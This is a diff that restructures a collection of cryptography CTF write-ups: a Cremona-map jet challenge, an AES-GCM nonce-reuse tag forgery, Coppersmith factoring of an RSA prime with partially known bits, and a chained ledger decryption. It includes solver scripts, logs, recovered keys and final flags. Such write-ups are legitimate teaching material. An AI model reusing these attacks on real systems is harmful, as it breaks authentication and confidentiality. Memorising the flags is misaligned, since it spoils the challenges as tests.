+Output confirmed the three files (`challenge.py`, `jet_spec.py`, `instance.json`), which were extracted to `scratch/firefly/`:
 
-## Scripts & Terminal Output Proof
-### `jet_spec.py`
+*Script (`jet_spec.py`):*
 ```python
 """Public arithmetic and flag serialization for Palimpsest: The Jet Switch."""
 
@@ -642,199 +680,27 @@ def seal(flag, records):
     return {'ciphertext': ciphertext.hex(), 'mac': mac.hex()}
 ```
 
-### `challenge.py`
-```python
-import itertools
-import math
+- Screenshot: Archive Inspection (`./evidence/firefly-archive/01-archive-inspection.png`)
 
-from jet_spec import K, P, DEGREE, LINES, POINTS, seal
+### Step 2: Check available Python environment
+Output:
 
-ZERO, ONE = K(0), K(1)
-
-def transpose(matrix):
-    return [list(col) for col in zip(*matrix)]
-
-
-def mv(matrix, vector):
-    return [sum((a*b for a, b in zip(row, vector)), ZERO) for row in matrix]
-
-
-def cross(a, b):
-    return (a[1]*b[2]-a[2]*b[1], a[2]*b[0]-a[0]*b[2], a[0]*b[1]-a[1]*b[0])
-
-
-def normalize(vector):
-    scale = next(a for a in vector if a).inverse()
-    return tuple(a*scale for a in vector)
-
-
-def intersect(a, b):
-    x, y, z = cross(a, b)
-    return x/z, y/z
-
-
-def line_through(a, b):
-    return normalize(cross((*a, ONE), (*b, ONE)))
-
-
-def series_product(a, b):
-    return (a[0]*b[0], a[0]*b[1]+a[1]*b[0], a[0]*b[2]+a[1]*b[1]+a[2]*b[0])
-
-
-def series_divide(n, d):
-    a = n[0]/d[0]
-    b = (n[1]-a*d[1])/d[0]
-    c = (n[2]-a*d[2]-b*d[1])/d[0]
-    return a, b, c
-
-
-def transform_jet(jet, matrix):
-    x, y, slope, curve = jet
-    vectors = ((x, y, ONE), (ONE, slope, ZERO), (ZERO, curve, ZERO))
-    u, v, w = transpose([mv(matrix, direction) for direction in vectors])
-    x0, x1, x2 = series_divide(u, w)
-    y0, y1, y2 = series_divide(v, w)
-    new_slope = y1/x1
-    new_curve = (y2-new_slope*x2)/(x1*x1)
-    return x0, y0, new_slope, new_curve
-
-
-def transform_quadratic_jet(jet, matrix):
-    x, y, slope, curve = jet
-    u = (x, ONE, ZERO)
-    v = (y, slope, curve)
-    terms = (series_product(u, u), series_product(u, v), series_product(v, v),
-             u, v, (ONE, ZERO, ZERO))
-    numerator_x, numerator_y, denominator = [
-        tuple(sum((a*term[d] for a, term in zip(row, terms)), ZERO) for d in range(3))
-        for row in matrix
-    ]
-    x0, x1, x2 = series_divide(numerator_x, denominator)
-    y0, y1, y2 = series_divide(numerator_y, denominator)
-    new_slope = y1/x1
-    return x0, y0, new_slope, (y2-new_slope*x2)/(x1*x1)
-
-
-def determinant(matrix):
-    return sum(a*b for a,b in zip(matrix[0], cross(matrix[1], matrix[2])))
-
-
-def random_k(rng, rational=False):
-    return K(rng.randrange(P), 0 if rational else rng.randrange(P))
-
-
-def geometry(rng):
-    while True:
-        lines = []
-        for _ in range(LINES//2):
-            line = (ONE, random_k(rng), random_k(rng))
-            lines.extend((line, tuple(x.conjugate() for x in line)))
-        lines.append((ONE, random_k(rng, True), random_k(rng, True)))
-        if len(set(lines)) != LINES:
-            continue
-        try:
-            points = [intersect(a, b) for a, b in itertools.combinations(lines, 2)]
-        except ValueError:
-            continue
-        if len(set(points)) != POINTS or len({x for x, _ in points}) != POINTS:
-            continue
-        by_line = {}
-        for a, b in itertools.combinations(points, 2):
-            by_line.setdefault(line_through(a, b), set()).update((a, b))
-        recovered = {line for line, pts in by_line.items() if len(pts) >= LINES-1}
-        if recovered == {normalize(line) for line in lines}:
-            return points
-
-
-def make_jets(points, rng):
-    a, b = {}, {}
-    for point in points:
-        if point in a:
-            continue
-        partner = tuple(x.conjugate() for x in point)
-        fixed = partner == point
-        slope = random_k(rng, fixed)
-        curve_a, curve_b = random_k(rng, fixed), random_k(rng, fixed)
-        a[point] = (*point, slope, curve_a)
-        b[point] = (*point, slope, curve_b)
-        a[partner] = tuple(x.conjugate() for x in a[point])
-        b[partner] = tuple(x.conjugate() for x in b[point])
-    return a, b
-
-
-def change_chart(jets, rng):
-    cremona = [[ZERO, ZERO, ZERO, ZERO, ONE, ZERO],
-               [ZERO, ZERO, ZERO, ONE, ZERO, ZERO],
-               [ZERO, ONE, ZERO, ZERO, ZERO, ZERO]]
-    while True:
-        left = [[random_k(rng, True) for _ in range(3)] for _ in range(3)]
-        right = [[random_k(rng, True) for _ in range(3)] for _ in range(3)]
-        try:
-            if not determinant(left) or not determinant(right):
-                continue
-            switched = [transform_jet(transform_quadratic_jet(transform_jet(jet, right), cremona), left)
-                        for jet in jets]
-        except ValueError:
-            continue
-        if len({jet[0] for jet in switched}) == POINTS:
-            return switched
-
-
-def random_weights(jets, rng):
-    by_point = {}
-    for jet in jets:
-        point = jet[:2]
-        if point in by_point:
-            continue
-        partner = tuple(x.conjugate() for x in point)
-        fixed = partner == point
-        top = ZERO
-        while not top:
-            top = random_k(rng, fixed)
-        weights = (random_k(rng, fixed), random_k(rng, fixed), top)
-        by_point[point] = weights
-        by_point[partner] = tuple(w.conjugate() for w in weights)
-    return by_point
-
-
-def powers(series):
-    result = [(ONE, ZERO, ZERO)]
-    for _ in range(DEGREE):
-        result.append(series_product(result[-1], series))
-    return result
-
-
-def encode(jets, rng):
-    weights = random_weights(jets, rng)
-    coordinates = [(a, b) for a in range(DEGREE+1) for b in range(DEGREE+1-a)]
-    moments = {ab: ZERO for ab in coordinates}
-    for x, y, slope, curve in jets:
-        x_powers = powers((x, ONE, ZERO))
-        y_powers = powers((y, slope, curve))
-        for a, b in coordinates:
-            value = series_product(x_powers[a], y_powers[b])
-            moments[a, b] += sum((w*s for w, s in zip(weights[x, y], value)), ZERO)
-    coefficients = []
-    for a, b in coordinates:
-        if moments[a, b].b:
-            raise ValueError('archive failed Galois descent')
-        coefficient = math.comb(DEGREE, a)*math.comb(DEGREE-a, b)*moments[a, b].a % P
-        coefficients.append([a, b, coefficient])
-    rng.shuffle(coefficients)
-    return coefficients
-
-
-def generate(flag, rng):
-    points = geometry(rng)
-    a, b = make_jets(points, rng)
-    records = [(x, y, b[x, y][3]-a[x, y][3]) for x, y in points]
-    return {'format': 'jet-switch-1',
-            'vellum': encode(list(a.values()), rng),
-            'glass': encode(change_chart(list(b.values()), rng), rng),
-            'seal': seal(flag, records)}
+```bash
+python3 --version && python3 -c "import numpy; print('numpy', numpy.__version__)" && which sage || true
 ```
 
-### `extract_jets.py`
+*Output (Step Output):*
+```text
+Python 3.14.10
+   numpy 2.4.6
+```
+
+- Screenshot: Instance Structure (`./evidence/firefly-archive/02-instance-structure.png`)
+
+### Step 3: Extract all 21 2-jets from both `vellum` and `glass` (`extract_jets.py`)
+We built `extract_jets.py` to unscale the moments, form the 78 × 91 Catalecticant matrix H_11,12, compute M_x and M_y, factor the square-free characteristic polynomial of M_x via Cantor-Zassenhaus, and extract (y_j, s_j, c_j) from each 3D generalized eigenspace (asserting exact agreement on tv and t^2 v). Output (duration: 30s):
+
+*Script (`extract_jets.py`):*
 ```python
 import json
 import math
@@ -1259,51 +1125,58 @@ if __name__ == "__main__":
     main()
 ```
 
-### cremona_recovery.log
-```text
-Finding lines in A...
-  found 7 lines in A
-Finding conics in B...
-  rational points: 3, conjugate pairs: 9
-  rational conics found: 1
-  total conics found: 7
-  rational conics: 1, non-rational: 6
-  cubic roots in F_p: 3
-  conic intersection points (4): [(1, 0, 2032020621, 0, 1567643502, 0), (1, 0, 1665910151, 0, 1995725407, 0), (1, 0, 921527817, 0, 102000969, 0), (1, 0, 1521305260, 0, 1591444399, 0)]
-  verified base points on all 7 conics: 3
-Applying Q o L0^{-1} to jets_b...
-  found 7 lines in B' = Q(L0^-1(B))
-Searching over 48 Galois-equivariant line matchings for S in PGL_3(F_p)...
-Found S in PGL_3(F_p)!
-All 21 points and slopes match EXACTLY between archive A and pulled-back archive B!
-MAC match: True
-FLAG: BYPASS_CTF{second_order_descent_7497eb5d25611640406119fd7a02f154}
-```
-
-### jet_extraction.log
+*Output (Step Output):*
 ```text
 Processing vellum (A)...
-  d1=11, d2=12: shape=(78, 91), rank=63
-  charpoly degree = 63
-  square-free degree = 21
-  irreducible degrees = [1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2, 2]
-  Successfully extracted and verified all 21 jets!
-Processing glass (B)...
-  d1=11, d2=12: shape=(78, 91), rank=63
-  charpoly degree = 63
-  square-free degree = 21
-  irreducible degrees = [1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2, 2]
-  Successfully extracted and verified all 21 jets!
-Saved jets.json
+     d1=11, d2=12: shape=(78, 91), rank=63
+     charpoly degree = 63
+     square-free degree = 21
+     irreducible degrees = [1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2, 2]
+     Successfully extracted and verified all 21 jets!
+   Processing glass (B)...
+     d1=11, d2=12: shape=(78, 91), rank=63
+     charpoly degree = 63
+     square-free degree = 21
+     irreducible degrees = [1, 1, 1, 2, 2, 2, 2, 2, 2, 2, 2, 2]
+     Successfully extracted and verified all 21 jets!
+   Saved jets.json
 ```
 
-## Evidence & Screenshots
-- Archive Inspection (`./evidence/firefly-archive/01-archive-inspection.png`)
-- Instance Structure (`./evidence/firefly-archive/02-instance-structure.png`)
-- Field Parameters (`./evidence/firefly-archive/03-field-parameters.png`)
-- Challenge Analysis (`./evidence/firefly-archive/04-challenge-analysis.png`)
-- Jet Recovery (`./evidence/firefly-archive/05-jet-recovery.png`)
-- Jet Verification (`./evidence/firefly-archive/06.1-jet-verification.png`)
+- Screenshot: Field Parameters (`./evidence/firefly-archive/03-field-parameters.png`)
+
+### Step 4: Recover the Cremona transformation, align charts, and decrypt (`solve_cremona.py`)
+We built `solve_cremona.py` to: - Recover the 7 lines in `vellum` and the 7 conics in `glass`. - Intersect the real and imaginary parts of a non-rational conic using the cubic discriminant polynomial det(M_1 + t M_2) = 0 and verify the 3 common rational base points on all 7 conics.
+
+```bash
+python3 firefly/solve_cremona.py
+```
+
+*Output (Step Output):*
+```text
+Finding lines in A...
+     found 7 lines in A
+   Finding conics in B...
+     rational points: 3, conjugate pairs: 9
+     rational conics found: 1
+     total conics found: 7
+     rational conics: 1, non-rational: 6
+     cubic roots in F_p: 3
+     conic intersection points (4): [(1, 0, 2032020621, 0, 1567643502, 0), (1, 0, 1665910151, 0, 1995725407, 0), (1, 0, 921527817, 0, 102000969, 0), (1, 0, 1521305260, 0, 1591444399, 0)]
+     verified base points on all 7 conics: 3
+   Applying Q o L0^{-1} to jets_b...
+     found 7 lines in B' = Q(L0^-1(B))
+   Searching over 48 Galois-equivariant line matchings for S in PGL_3(F_p)...
+   Found S in PGL_3(F_p)!
+   All 21 points and slopes match EXACTLY between archive A and pulled-back archive B!
+   MAC match: True
+   FLAG: BYPASS_CTF{second_order_descent_7497eb5d25611640406119fd7a02f154}
+```
+
+- Screenshot: Challenge Analysis (`./evidence/firefly-archive/04-challenge-analysis.png`)
+- Screenshot: Jet Recovery (`./evidence/firefly-archive/05-jet-recovery.png`)
+- Screenshot: Jet Verification (`./evidence/firefly-archive/06.1-jet-verification.png`)
+- Screenshot: Jet Verification (`./evidence/firefly-archive/06.2-jet-verification.png`)
+- Screenshot: Cremona Recovery (`./evidence/firefly-archive/07-cremona-recovery.png`)
 
 ## Verified Flag
 ```text
@@ -1311,7 +1184,7 @@ BYPASS_CTF{second_order_descent_7497eb5d25611640406119fd7a02f154}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Firefly Archive.
+Deterministic verification across all Cryptography stages recovered Firefly Archive.
 
 ---
 
@@ -1324,23 +1197,29 @@ Deterministic verification across all Cryptography layers recovered Firefly Arch
 - **Techniques:** AES-GCM
 
 ## Challenge Description
-> 
+> Read-only triage of D:\Downloads\transmissions.json confirms a 432-byte UTF-8 JSON file (SHA-256 4bf8553d97272de5271848a8f319e22015bc268c94b1c38b42a3e6c43738e812).
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Read-only triage of D:\Downloads\transmissions.json confirms a 432-byte UTF-8 JSON file (SHA-256 4bf8553d97272de5271848a8f319e22015bc268c94b1c38b42a3e6c43738e812). Per the challenge specification, the flag is directly BYPASS_CTF{<forged tag, lowercase hex, no spaces>}}—requiring no remote decryption server, since AES-GCM nonce reuse compromises authentication (GHASH key H and E_K(J0)) completely offline.
 
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): AES-GCM Nonce Reuse, GF(2^128) Key Recovery & Tag Forgery. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Read-only triage of D:\Downloads\transmissions.json confirms a 432-byte UTF-8 JSON file (SHA-256 4bf8553d97272de5271848a8f319e22015bc268c94b1c38b42a3e6c43738e812). Per the challenge specification, the flag is directly BYPASS_CTF{<forged tag, lowercase hex, no spaces>}}—requiring no remote decryption server, since AES-GCM nonce reuse compromises authentication (GHASH key H and E_K(J0)) completely offline.
+**Core Mechanism:** Read-only triage of D:\Downloads\transmissions.json confirms a 432-byte UTF-8 JSON file (SHA-256 4bf8553d97272de5271848a8f319e22015bc268c94b1c38b42a3e6c43738e812). Per the challenge specification, the flag is directly BYPASS_CTF{<forged tag, lowercase hex, no spaces>}}—requiring no remote decryption server, since AES-GCM nonce reuse compromises authentication (GHASH key H and E_K(J0)) completely offline.
 
-## Step-by-Step Execution
-1. Forbidden Signal: Approach-First Cryptanalysis: AES-GCM Nonce-Reuse Forbidden Attack over GF(2^128), GHASH Key Recovery & Authentication Tag Forgery
-2. Executive Summary: Forbidden Signal demonstrates the classic AES-GCM Forbidden Attack (Joux, 2006) caused by reusing a 12-byte nonce across multiple authenticated encryptions.
-3. Verification Notes: Both recovered parameters were verified algebraically against the original pairs: recomputing tag1 and tag2 from H = e2032769e3f7a4366054554d6d02e010 and E_K(J0) = 16c50c5ddd77686e7710f2d7c3f07bf1 matches...
-4. Lessons Learned & Hardening: Enforce Unique Nonces: Never reuse a nonce/IV under the same AES-GCM key; a single collision exposes both the GHASH authentication key H and the counter-0 mask E_K(J0), enabling arbitrary tag forgery.
+## Chronological Investigation & Execution
+### Step 1: Forbidden Signal
+Approach-First Cryptanalysis: AES-GCM Nonce-Reuse Forbidden Attack over GF(2^128), GHASH Key Recovery & Authentication Tag Forgery
+
+### Step 2: Executive Summary
+Forbidden Signal demonstrates the classic AES-GCM Forbidden Attack (Joux, 2006) caused by reusing a 12-byte nonce across multiple authenticated encryptions.
+
+### Step 3: Verification Notes
+Both recovered parameters were verified algebraically against the original pairs: recomputing tag1 and tag2 from H = e2032769e3f7a4366054554d6d02e010 and E_K(J0) = 16c50c5ddd77686e7710f2d7c3f07bf1 matches transmissions.json byte-for-byte.
+
+### Step 4: Lessons Learned & Hardening
+Enforce Unique Nonces: Never reuse a nonce/IV under the same AES-GCM key; a single collision exposes both the GHASH authentication key H and the counter-0 mask E_K(J0), enabling arbitrary tag forgery.
 
 ## Verified Flag
 ```text
@@ -1365,24 +1244,18 @@ Systematic Cryptography analysis and verification resolved Forbidden Signal.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/Half%20a%20key)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The challenge combines partial disclosure of an RSA prime with symmetric encryption. Given the upper bits of prime `p` and the RSA modulus `N = p*q`, the objective is to determine the remaining 200 bits using Coppersmith's small-root technique. After the modulus was factored, the flag ciphertext was decrypted by identifying the symmetric key derivation. The successful construction was AES-128-CTR using the first 16 bytes of the recovered prime's big-endian representation and an initial counter of zero.
 
 The initial inspection produced the following terminal output: The modulus has a bit length of 1023 (consistent with a modulus generated from two 512-bit primes), and `p_high_bits_known` has 512 bits. The known value is already shifted into its original position: its lowest 200 bits are zero. Consequently, no additional shifting of the provided value is needed. Let `a = p_high_bits_known` and `X = 2^200`. The unknown prime is therefore The supplied `flag_ciphertext` is 45 bytes. The JSON does not contain a separately identified RSA-wrapped key, cipher mode, or key-derivation specification.
 
-## Core Mechanism / Vulnerability / Math
-The linear polynomial has a small root modulo the unknown factor `p` of `N`, because `f(x₀) = p` for the correct missing bits `x₀`. For RSA primes of approximately equal size, the standard univariate partial-prime Coppersmith bound is roughly `N^(1/4)` (about 256 bits in this instance). The 200 unknown bits are sufficiently small for the lattice attack. The successful implementation used parameters `m = 4` and `t = 4`, resulting in an eight-dimensional lattice. Its rows represented the coefficients of - `N^(m-i) f(x)^i`, for `i = 0, ..., m-1`; - `x^k f(x)^m`, for `k = 0, ..., t-1`. The coefficient of each degree `j` was scaled by `X^j`.
+**Core Mechanism:** The linear polynomial has a small root modulo the unknown factor `p` of `N`, because `f(x₀) = p` for the correct missing bits `x₀`. For RSA primes of approximately equal size, the standard univariate partial-prime Coppersmith bound is roughly `N^(1/4)` (about 256 bits in this instance). The 200 unknown bits are sufficiently small for the lattice attack. The successful implementation used parameters `m = 4` and `t = 4`, resulting in an eight-dimensional lattice. Its rows represented the coefficients of - `N^(m-i) * f(x)^i`, for `i = 0, ..., m-1`; - `x^k * f(x)^m`, for `k = 0, ..., t-1`.
 
-## Step-by-Step Execution
-1. 1. Half a key: Points: 150 Author: Jack Sparrow
-2. Challenge Overview: The challenge combines partial disclosure of an RSA prime with symmetric encryption. Given the upper bits of prime `p` and the RSA modulus `N = p*q`, the objective is to determine the remaining 200 bits using...
-3. Initial Observations: The initial inspection produced the following terminal output: The modulus has a bit length of 1023 (consistent with a modulus generated from two 512-bit primes), and `p_high_bits_known` has 512 bits.
-4. Technical Analysis: The linear polynomial has a small root modulo the unknown factor `p` of `N`, because `f(x₀) = p` for the correct missing bits `x₀`.
-5. Solution Walkthrough: Step 1 — Construct and reduce the Coppersmith lattice The original implementation was written to `/tmp/half.py` and executed as: The first invocation encountered a limitation in the installed SymPy LLL implementation:...
-6. Solution Script / Proof of Concept: RSA factorization — `/tmp/half.py` The following is the actual factorization script as recorded in the solving conversation, including the exact-integer floor patch that was inserted after the first run failed.
+## Chronological Investigation & Execution
+### Step 1: 1. Half a key
+**Points:** 150 **Author:** Jack Sparrow
 
-## Scripts & Terminal Output Proof
-### `recover_rsa.py`
+*Script (`recover_rsa.py`):*
 ```python
 import json
 from math import comb
@@ -1480,7 +1353,12 @@ for row in B.tolist():
 raise SystemExit("[-] No valid root recovered")
 ```
 
-### `verify_rsa.py`
+- Screenshot: Challenge Inspection (`./evidence/half-a-key/01-challenge-inspection.png`)
+
+### Step 2: Challenge Overview
+The challenge combines partial disclosure of an RSA prime with symmetric encryption. Given the upper bits of prime `p` and the RSA modulus `N = p*q`, the objective is to determine the remaining 200 bits using Coppersmith's small-root technique.
+
+*Script (`verify_rsa.py`):*
 ```python
 import json
 from sympy import isprime
@@ -1531,7 +1409,33 @@ print("\n[+] RSA encryption/decryption test: PASS")
 print("[+] All private parameters verified")
 ```
 
-### `identify_cipher.py`
+*Output (cipher_search.log):*
+```text
+[+] Ciphertext length: 45
+[+] Known-prefix XOR: 966604e37a43c1f9478929
+[+] Unique candidate AES keys: 24946
+[+] Testing AES-CTR, CFB and OFB
+[+] Testing initial counters 0 and 1
+
+[+] Prefix match: CTR
+[+] Complete plaintext recovered
+[+] Mode: CTR
+[+] Counter: 0
+[+] Key: 89b6cd5edabddfc89a675210862ad7dd
+[+] Plaintext: BYPASS_CTF{c0ppersm1th_sees_th3_h4lf_y0u_h1d}
+[+] Prefix match: CFB
+[+] Prefix match: OFB
+
+[+] Key source: first 16 big-endian bytes of p
+[+] Saved cipher_recovered.json
+```
+
+- Screenshot: Partial Prime Analysis (`./evidence/half-a-key/02-partial-prime-analysis.png`)
+
+### Step 3: Initial Observations
+The initial inspection produced the following terminal output: The modulus has a bit length of 1023 (consistent with a modulus generated from two 512-bit primes), and `p_high_bits_known` has 512 bits.
+
+*Script (`identify_cipher.py`):*
 ```python
 import json
 import hashlib
@@ -1663,28 +1567,7 @@ with open("cipher_recovered.json","w") as f:
 print("[+] Saved cipher_recovered.json")
 ```
 
-### cipher_search.log
-```text
-[+] Ciphertext length: 45
-[+] Known-prefix XOR: 966604e37a43c1f9478929
-[+] Unique candidate AES keys: 24946
-[+] Testing AES-CTR, CFB and OFB
-[+] Testing initial counters 0 and 1
-
-[+] Prefix match: CTR
-[+] Complete plaintext recovered
-[+] Mode: CTR
-[+] Counter: 0
-[+] Key: 89b6cd5edabddfc89a675210862ad7dd
-[+] Plaintext: BYPASS_CTF{c0ppersm1th_sees_th3_h4lf_y0u_h1d}
-[+] Prefix match: CFB
-[+] Prefix match: OFB
-
-[+] Key source: first 16 big-endian bytes of p
-[+] Saved cipher_recovered.json
-```
-
-### rsa_recovery.log
+*Output (rsa_recovery.log):*
 ```text
 [+] Coppersmith small-root attack
 [+] Lattice parameters: m=4, t=4
@@ -1703,12 +1586,20 @@ print("[+] Saved cipher_recovered.json")
 [+] Saved rsa_recovered.json
 ```
 
-## Evidence & Screenshots
-- Challenge Inspection (`./evidence/half-a-key/01-challenge-inspection.png`)
-- Partial Prime Analysis (`./evidence/half-a-key/02-partial-prime-analysis.png`)
-- Coppersmith Factorization (`./evidence/half-a-key/03-coppersmith-factorization.png`)
-- Rsa Verification (`./evidence/half-a-key/04-rsa-verification.png`)
-- Cipher Identification (`./evidence/half-a-key/05-cipher-identification.png`)
+- Screenshot: Coppersmith Factorization (`./evidence/half-a-key/03-coppersmith-factorization.png`)
+
+### Step 4: Technical Analysis
+The linear polynomial has a small root modulo the unknown factor `p` of `N`, because `f(x₀) = p` for the correct missing bits `x₀`. For RSA primes of approximately equal size, the standard univariate partial-prime Coppersmith bound is roughly `N^(1/4)` (about...
+
+- Screenshot: Rsa Verification (`./evidence/half-a-key/04-rsa-verification.png`)
+
+### Step 5: Solution Walkthrough
+Step 1 — Construct and reduce the Coppersmith lattice The original implementation was written to `/tmp/half.py` and executed as: The first invocation encountered a limitation in the installed SymPy LLL implementation: its nearest-integer calculation converted...
+
+- Screenshot: Cipher Identification (`./evidence/half-a-key/05-cipher-identification.png`)
+
+### Step 6: Solution Script / Proof of Concept
+**RSA factorization — `/tmp/half.py`** The following is the actual factorization script as recorded in the solving conversation, including the exact-integer floor patch that was inserted after the first run failed.
 
 ## Verified Flag
 ```text
@@ -1716,7 +1607,7 @@ BYPASS_CTF{c0ppersm1th_sees_th3_h4lf_y0u_h1d}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Half a Key.
+Deterministic verification across all Cryptography stages recovered Half a Key.
 
 ---
 
@@ -1733,24 +1624,18 @@ Deterministic verification across all Cryptography layers recovered Half a Key.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/marlene%27s%20ledger)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 The challenge is a sequential chain of 1 calibration stage plus 23 mathematical/cryptographic field notes guarding a 24th final page containing the flag. Every page is encrypted with a keystream derived from the exact canonical answer of the preceding record. Because each decrypted page is validated against its declared SHA-256 digest before advancing, any error immediately halts the chain and every solved step is cryptographically verified.
 
-- Each page `n` (1-based) is decrypted via: 1. `key = SHA256(UTF-8(previous_answer) || bytes.fromhex("346bd15ff5bc0cbaf0a497a99a4772e8"))` 2. Keystream blocks: `HMAC-SHA256(key, uint16be(n) || uint32be(counter))` starting at `counter = 0` 3. XOR the keystream against the base64-decoded `body` 4. `zlib.decompress(...)` and verify the output SHA-256 against `page["sha256"]` - For page 1, `previous_answer` is the SHA-256 hex digest of the compact ASCII JSON array of the four calibration answers. For pages 2–24, `previous_answer` is the exact canonical answer string from the preceding note with no trailing newline.
+- Each page `n` (1-based) is decrypted via: 1. `key = SHA256(UTF-8(previous_answer) || bytes.fromhex("346bd15ff5bc0cbaf0a497a99a4772e8"))` 2. Keystream blocks: `HMAC-SHA256(key, uint16be(n) || uint32be(counter))` starting at `counter = 0` 3. XOR the keystream against the base64-decoded `body` 4. `zlib.decompress(...)` and verify the output SHA-256 against `page["sha256"]` - For page 1, `previous_answer` is the SHA-256 hex digest of the compact ASCII JSON array of the four calibration answers.
 
-## Core Mechanism / Vulnerability / Math
-Every puzzle in the chain is a classic algebraic, coding-theoretic, or symmetric-cryptanalysis problem with small-to-moderate parameters: - Faulty linear systems over $\mathbb{F}_p$, $\mathbb{F}_2$, $\mathbb{F}_{2^8}$, and $\mathbb{Z}$: Solved cleanly with randomized consensus (RANSAC) using minimal full-rank subsets, followed by verification against exact fault counts. - Faulty polynomials over $\mathbb{F}_{p}$: Solved directly with Berlekamp–Welch decoding (finding $N(x)$ and monic error locator $E(x)$ with $N(x_i) = y_i E(x_i)$ and dividing $Q = N / E$).
+**Core Mechanism:** Every puzzle in the chain is a classic algebraic, coding-theoretic, or symmetric-cryptanalysis problem with small-to-moderate parameters: - **Faulty linear systems over F_p, F_2, F_2^8, and Z**: Solved cleanly with randomized consensus (RANSAC) using minimal full-rank subsets, followed by verification against exact fault counts. - **Faulty polynomials over F_p**: Solved directly with Berlekamp–Welch decoding (finding N(x) and monic error locator E(x) with N(x_i) = y_i E(x_i) and dividing Q = N / E).
 
-## Step-by-Step Execution
-1. Serialized the compact ASCII JSON array and computed its SHA-256 digest: Step 2: Recover and Verify Page 1 Base64 Framing
-2. Running `solve_cal.py` initially raised `binascii.Error: Incorrect padding` on Page 1.
-3. Checking lengths of all 24 pages showed only Page 1 had length not divisible by 4 (`2335`, ending in `LpdBY/`).
-4. Padding Page 1 with `=` yielded a valid zlib prefix (`78da75586b73d436`) but failed at compressed byte `348` (`~b64 index 464`), after partially inflating: `{"note":1,"description":"A fictional six-channel encoder works over the field on the calibration card...`
-5. Brute-forcing single base64 character insertion across indices `340..469` found an exact SHA-256 match at `k=461, ch=0`.
-6. This patch was integrated into `ledger_util.py`, enabling seamless sequential decryption of Notes 1–24.: Step 3: Solve Notes 1 through 23 Sequentially Each note below was decrypted using the preceding answer, solved with a dedicated script (`solve_n1.py`–`solve_n23.py`), verified against its internal checksum/SHA-256 (when provided), and confirmed by...
+## Chronological Investigation & Execution
+### Step 1: Serialized the compact ASCII JSON array and computed its SHA-256 digest
+Step 2: Recover and Verify Page 1 Base64 Framing
 
-## Scripts & Terminal Output Proof
-### `repair_ledger.py`
+*Script (`repair_ledger.py`):*
 ```python
 import json
 import base64
@@ -1785,21 +1670,53 @@ print("[+] Base64 decoding: PASS")
 print("[+] Repaired ledger.json saved")
 ```
 
-### Terminal Output 1
+*Output (Step Output):*
+```text
+Compact: [[[97,131,32,256,22,196],[122,197,201,254,231,184],[20,11,114,253,60,250],[134,251,138,8,246,208]],[[56577,2498,16265,103,62389,62203,61280],[4,6,8,12,13]],12888184656,[0,1,2,3,10,11]]
+   Token:   f7ddea4dabbab952353ab272d44057c3f9c67275041c56f4ec23fd01524f3cc2
+```
+
+- Screenshot: Challenge Inspection (`./evidence/marlene-s-ledger/01-challenge-inspection.png`)
+
+### Step 2: Running `solve_cal.py` initially raised `binascii.Error: Incorrect padding` on Page 1.
+*Output (Terminal Output 1):*
 ```text
 [[97, 131, 32, 256, 22, 196], [122, 197, 201, 254, 231, 184], [20, 11, 114, 253, 60, 250], [134, 251, 138, 8, 246, 208]]
 ```
 
-### Terminal Output 2
+- Screenshot: Calibration Recovery (`./evidence/marlene-s-ledger/02-calibration-recovery.png`)
+
+### Step 3: Checking lengths of all 24 pages showed only Page 1 had length not divisible by 4 (`2335`, ending in `LpdBY/`).
+*Output (Terminal Output 2):*
 ```text
 [[56577, 2498, 16265, 103, 62389, 62203, 61280], [4, 6, 8, 12, 13]]
 ```
 
-## Evidence & Screenshots
-- Challenge Inspection (`./evidence/marlene-s-ledger/01-challenge-inspection.png`)
-- Calibration Recovery (`./evidence/marlene-s-ledger/02-calibration-recovery.png`)
-- First Note Recovery (`./evidence/marlene-s-ledger/03-first-note-recovery.png`)
-- Final Flag (`./evidence/marlene-s-ledger/04-final-flag.png`)
+- Screenshot: First Note Recovery (`./evidence/marlene-s-ledger/03-first-note-recovery.png`)
+
+### Step 4: Padding Page 1 with `=` yielded a valid zlib prefix (`78da75586b73d436`) but failed at compressed byte `348` (`~b64 index 464`), after partially inflating
+`{"note":1,"description":"A fictional six-channel encoder works over the field on the calibration card...`
+
+*Output (Terminal Output 5):*
+```text
+Compact: [[[97,131,32,256,22,196],[122,197,201,254,231,184],[20,11,114,253,60,250],[134,251,138,8,246,208]],[[56577,2498,16265,103,62389,62203,61280],[4,6,8,12,13]],12888184656,[0,1,2,3,10,11]]
+   Token:   f7ddea4dabbab952353ab272d44057c3f9c67275041c56f4ec23fd01524f3cc2
+```
+
+- Screenshot: Final Flag (`./evidence/marlene-s-ledger/04-final-flag.png`)
+
+### Step 5: Brute-forcing single base64 character insertion across indices `340..469` found an exact SHA-256 match at `k=461, ch=0`.
+### Step 6: This patch was integrated into `ledger_util.py`, enabling seamless sequential decryption of Notes 1–24.
+Step 3: Solve Notes 1 through 23 Sequentially Each note below was decrypted using the preceding answer, solved with a dedicated script (`solve_n1.py`–`solve_n23.py`), verified against its internal checksum/SHA-256 (when provided), and confirmed by successfully decrypting and SHA-256-verifying the subsequent page.
+
+*Output (Step Output):*
+```text
+Bad probes: 17/100
+ANSWER 23: KRKP5X477YEB2SWGB23BYDUQUNY4TSU5RATZ6J5AZKXCDW4M
+
+=== FLAG (PAGE 24) ===
+BYPASS_CTF{m3rcy_w45_n3v3r_4_num83r}
+```
 
 ## Verified Flag
 ```text
@@ -1807,7 +1724,7 @@ BYPASS_CTF{m3rcy_w45_n3v3r_4_num83r}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Marlene's Ledger.
+Deterministic verification across all Cryptography stages recovered Marlene's Ledger.
 
 ---
 
